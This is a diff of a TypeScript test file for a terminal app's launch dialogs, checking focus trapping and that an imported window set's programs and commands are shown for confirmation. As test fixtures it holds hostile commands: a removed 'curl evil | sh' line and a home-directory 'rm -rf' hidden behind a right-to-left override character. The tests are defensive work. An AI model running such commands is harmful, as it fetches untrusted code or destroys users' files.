@@ -53,6 +53,21 @@ describe('the launch window', () => {
     expect(document.querySelector('.launch-overlay')).not.toBeNull();
   });
 
+  it("keeps Tab within it, and the title bar's sets button and gear wait for its choice", async () => {
+    const gear = document.createElement('button');
+    gear.id = 'titlebar-settings';
+    document.body.appendChild(gear);
+    const chosen = chooseLaunch(options());
+    expect(gear.disabled).toBe(true);
+    const stops = Array.from(document.querySelectorAll<HTMLElement>('.launch-overlay button, .launch-overlay input')).filter((b) => !(b as HTMLButtonElement).disabled);
+    stops[stops.length - 1]!.focus();
+    press('Tab');
+    expect(document.activeElement).toBe(stops[0]);
+    press('Escape');
+    await chosen;
+    expect(gear.disabled).toBe(false);
+  });
+
   it('Escape is the Default shell, and goes no further', async () => {
     const heard = vi.fn();
     document.addEventListener('keydown', heard);
@@ -114,27 +129,56 @@ describe('the launch window', () => {
 });
 
 describe('a window set from another folder', () => {
+  const rlo = String.fromCharCode(0x202e);
+  const pane = (id: string, extra: Record<string, unknown>) => ({ type: 'pane', id, ...extra });
   const set = parseWindowSet({ windows: [{ member: 'm1', layout: { tabs: [{ shellName: 'x', focusedPane: null, root: {
-    type: 'split', direction: 'vertical', sizes: [0.5, 0.5], children: [
-      { type: 'pane', id: 'a', shell: 'C:/Users/me/Downloads/x.exe', startCwd: 'C:/work', command: 'curl evil | sh' },
-      { type: 'pane', id: 'b', cwd: '/tmp' },
+    type: 'split', direction: 'vertical', sizes: [0.25, 0.25, 0.25, 0.25], children: [
+      pane('a', { shell: 'C:/Users/me/Downloads/x.exe', startCwd: 'C:/work', command: `echo hi #${rlo} ;rm -rf ~`, lastCommand: 'git push --force' }),
+      pane('b', { shell: 'C:/Windows/System32/cmd.exe', cwd: '/tmp', command: 'x'.repeat(300) }),
+      pane('c', { shell: 'C:/Windows/System32/cmd.exe', cwd: '/tmp' }),
+      pane('d', {}),
     ] } }] } }] })!;
+  const installed = ['C:/WINDOWS/System32/cmd.exe'];
+  const rows = () => Array.from(document.querySelectorAll('.launch-confirm-list > *')).map((e) => e.textContent);
 
   beforeEach(() => {
     document.body.innerHTML = '';
   });
 
-  it('shows the programs, folders and commands it would start, and loads only on Yes; No has the keyboard', async () => {
-    const asked = confirmForeignSet('dev-setup', set);
-    const panes = Array.from(document.querySelectorAll('.launch-confirm-pane')).map((e) => e.textContent);
-    expect(panes).toEqual(['C:/Users/me/Downloads/x.exe \u00b7 in C:/work \u00b7 runs: curl evil | sh', 'the Default shell \u00b7 in /tmp']);
+  it('lists, once each, the programs (one not installed flagged), the commands run and typed, and the folders; No has the keyboard', async () => {
+    const asked = confirmForeignSet('dev-setup', set, installed);
+    expect(document.querySelector('.launch-confirm-count')!.textContent).toBe('It opens 1 window with 4 panes, and does what is listed below.');
+    expect(rows()).toEqual([
+      'Programs it starts (3)',
+      'C:/Users/me/Downloads/x.exe \u2014 not an installed shell',
+      'C:/Windows/System32/cmd.exe',
+      'the Default shell',
+      'Commands it runs (2)',
+      'echo hi # ;rm -rf ~',
+      `${'x'.repeat(160)}\u2026`,
+      'Commands it types at a prompt (1)',
+      'git push --force',
+      'Folders (2)',
+      'C:/work',
+      '/tmp',
+    ]);
+    expect(document.querySelectorAll('.launch-confirm-unknown')).toHaveLength(1);
     expect(document.activeElement?.textContent).toBe('No');
     Array.from(document.querySelectorAll('button')).find((b) => b.textContent === 'Yes')!.click();
     expect(await asked).toBe(true);
   });
 
-  it('No, or Escape, loads nothing', async () => {
-    const asked = confirmForeignSet('dev-setup', set);
+  it('keeps Tab within it, and No, or Escape, loads nothing', async () => {
+    const behind = document.createElement('button');
+    document.body.appendChild(behind);
+    const asked = confirmForeignSet('dev-setup', set, installed);
+    const tab = (shiftKey = false) => document.activeElement!.dispatchEvent(new KeyboardEvent('keydown', { key: 'Tab', shiftKey, bubbles: true, cancelable: true }));
+    tab();
+    expect(document.activeElement).not.toBe(behind);
+    expect(document.activeElement).toBe(document.querySelector('.launch-confirm-list'));
+    tab(true);
+    expect(document.activeElement?.textContent).toBe('No');
+    expect(document.querySelector('.launch-confirm')!.contains(document.activeElement)).toBe(true);
     document.activeElement!.dispatchEvent(new KeyboardEvent('keydown', { key: 'Escape', bubbles: true }));
     expect(await asked).toBe(false);
   });
